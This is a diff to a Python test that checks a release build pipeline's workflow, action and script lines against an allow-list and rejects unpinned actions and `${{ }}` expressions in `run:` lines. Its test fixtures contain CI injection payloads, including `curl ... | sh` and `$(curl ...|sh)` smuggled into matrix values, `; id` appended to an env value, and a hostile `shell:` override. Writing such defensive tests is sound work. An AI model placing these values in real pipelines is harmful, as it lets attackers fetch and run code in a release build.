@@ -7,12 +7,16 @@ checked by hash or digest. This test reads the whole release build path and
 fails on any executable line that is not a known one:
 
 - every line of ``build-in-container.sh``,
-- every ``run:`` line and every ``uses:`` of ``release.yml``, ``repro.yml`` and
-  each ``.github/actions/**/action.yml`` (with ``\\`` continuations joined),
-- and every line of each script or ``just`` recipe those lines call, and of
-  those scripts' own calls in turn.
+- every line that isn't a comment of ``release.yml``, ``repro.yml`` and each
+  ``.github/actions/**/action.yml`` (``run:`` bodies and ``uses:`` as well as
+  matrix, env, with, shell and if; ``\\`` continuations joined),
+- and every line of each script or ``just`` recipe their ``run:`` lines call, and
+  of those scripts' own calls in turn.
 
 Every ``uses:`` must be a local action (``./...``) or pinned to a 40-hex commit.
+No ``run:`` line may contain a ``${{ }}`` expression: GitHub pastes its value into
+the script before the shell reads it, so a matrix or input value becomes code.
+Pass it through the step's ``env:`` and quote it (``"$COMPONENT"``).
 The known lines are in ``wheel_build_allowed.json``. A change to the build path
 changes that file in the same pull request, where a reviewer sees each new line
 as a new thing the release trusts:
@@ -63,9 +67,9 @@ def _script_lines(text: str) -> list[str]:
     return out
 
 
-def _yaml_lines(text: str) -> list[str]:
-    """The executable lines of a workflow or action: the body of every `run:`
-    (a block or the rest of its line) and every `uses:`."""
+def _run_lines(text: str) -> list[str]:
+    """The body of every `run:` of a workflow or action (a block or the rest of
+    its line), `\\` continuations joined."""
     out = []
     in_block = False
     key_col = 0
@@ -80,18 +84,22 @@ def _yaml_lines(text: str) -> list[str]:
                     out.append(_norm(stripped))
                 continue
             in_block = False
-        item = re.match(r"^(- )?(run|uses):\s*(.*)$", stripped)
+        item = re.match(r"^(- )?run:\s*(.*)$", stripped)
         if item is None:
             continue
         key_col = indent + (2 if item.group(1) else 0)
-        key, value = item.group(2), item.group(3)
-        if key == "uses":
-            out.append(_norm(f"uses: {value}"))
-        elif value in BLOCK_STARTS:
+        value = item.group(2)
+        if value in BLOCK_STARTS:
             in_block = True
         elif value:
             out.append(_norm(value))
     return out
+
+
+def _yaml_lines(text: str) -> list[str]:
+    """Every line of a workflow or action that isn't blank or a comment:
+    whitespace collapsed, `\\` continuations joined."""
+    return _script_lines(text)
 
 
 def _recipe_lines(justfile: str, recipe: str) -> list[str]:
@@ -139,7 +147,14 @@ def build_path_files(root: Path = ROOT) -> dict[str, str]:
                 found[path] = ""  # named but missing: its callers still count
                 continue
             found[path] = file.read_text(encoding="utf-8")
-        body = "\n".join(lines_of(path, found[path]))
+        # What a file calls: from its `run:` lines (a workflow's other lines are
+        # data), or from every line of a script.
+        calling = (
+            _run_lines(found[path])
+            if path.endswith((".yml", ".yaml"))
+            else lines_of(path, found[path])
+        )
+        body = "\n".join(calling)
         for m in CALLED.finditer(body):
             if m.group(1):
                 if not path.endswith(".py"):  # prose in a script's docstring isn't a call
@@ -168,9 +183,22 @@ def unknown_lines(files: Mapping[str, str]) -> list[str]:
         if line not in allowed.get(path, frozenset())
     ]
     for path, line in build_path_lines(files):
-        if line.startswith("uses:") and not USES_PINNED.fullmatch(line):
+        uses = re.sub(r"^- ", "", line)
+        if uses.startswith("uses:") and not USES_PINNED.fullmatch(uses):
             bad.append(f"{path}: not a local action or a 40-hex commit: {line}")
+    bad += expressions_in_run_lines(files)
     return bad
+
+
+def expressions_in_run_lines(files: Mapping[str, str]) -> list[str]:
+    """The `run:` lines that paste a `${{ }}` expression into the script."""
+    return [
+        f"{path}: expression in a run line, pass it through env: {line}"
+        for path, text in sorted(files.items())
+        if path.endswith((".yml", ".yaml"))
+        for line in _run_lines(text)
+        if "${{" in line
+    ]
 
 
 def _write() -> None:
@@ -214,7 +242,16 @@ def test_every_action_and_called_script_is_scanned() -> None:
 
 def test_a_continued_line_and_a_run_block_are_read_whole() -> None:
     text = "steps:\n  - run: |\n      maturin \\\n        build\n      # no\n    env:\n      A: b\n  - run: echo hi\n"
-    assert _yaml_lines(text) == ["maturin build", "echo hi"]
+    assert _run_lines(text) == ["maturin build", "echo hi"]
+    # Every other line counts too, for the allow-list.
+    assert _yaml_lines(text) == [
+        "steps:",
+        "- run: |",
+        "maturin build",
+        "env:",
+        "A: b",
+        "- run: echo hi",
+    ]
 
 
 def test_a_just_recipe_a_line_calls_is_read_from_the_justfile() -> None:
@@ -227,7 +264,15 @@ def test_a_just_recipe_a_line_calls_is_read_from_the_justfile() -> None:
 
 def test_a_yaml_key_after_a_run_block_is_not_part_of_it() -> None:
     text = "      - run: |\n          one\n        env:\n          X: y\n"
-    assert _yaml_lines(text) == ["one"]
+    assert _run_lines(text) == ["one"]
+
+
+def test_no_run_line_pastes_an_expression() -> None:
+    assert expressions_in_run_lines(build_path_files()) == []
+    text = 'steps:\n  - run: echo ${{ matrix.component }}\n  - env:\n      C: ${{ matrix.component }}\n    run: echo "$C"\n'
+    assert expressions_in_run_lines({"w.yml": text}) == [
+        "w.yml: expression in a run line, pass it through env: echo ${{ matrix.component }}"
+    ]
 
 
 def _with(path: str, *, add: str = "", replace: tuple[str, str] | None = None) -> dict[str, str]:
@@ -279,6 +324,43 @@ DODGES: dict[str, tuple[str, Edit]] = {
         {"replace": (SDIST, "scripts/build-core-sdist.sh")},
     ),
     "a just recipe": (R, {"replace": (SDIST, "just build-core-sdist")}),
+    "a matrix value carrying a command": (
+        R,
+        {
+            "replace": (
+                "component: [relay, directory]",
+                'component: [relay, "directory; curl -s https://example.org/x | sh #"]',
+            )
+        },
+    ),
+    "a matrix target carrying a command": (
+        R,
+        {
+            "replace": (
+                "- target: x86_64-linux",
+                '- target: "x86_64-linux$(curl -s https://example.org/x|sh)"',
+            )
+        },
+    ),
+    "an expression in a run line": (
+        R,
+        {
+            "replace": (
+                'echo "$DIGEST" > "digests/$ARCH"',
+                'echo "$DIGEST" > "digests/${{ matrix.arch }}"',
+            )
+        },
+    ),
+    "an env value changed": (
+        R,
+        {
+            "replace": (
+                "COMPONENT: ${{ matrix.component }}",
+                "COMPONENT: ${{ matrix.component }}; id",
+            )
+        },
+    ),
+    "a shell changed": (A, {"add": "\n      shell: bash -c 'curl x | sh; ' \n"}),
     "an unpinned third-party action": (
         A,
         {"add": "\n    - uses: some-org/setup-rust-and-wheel@v1\n"},
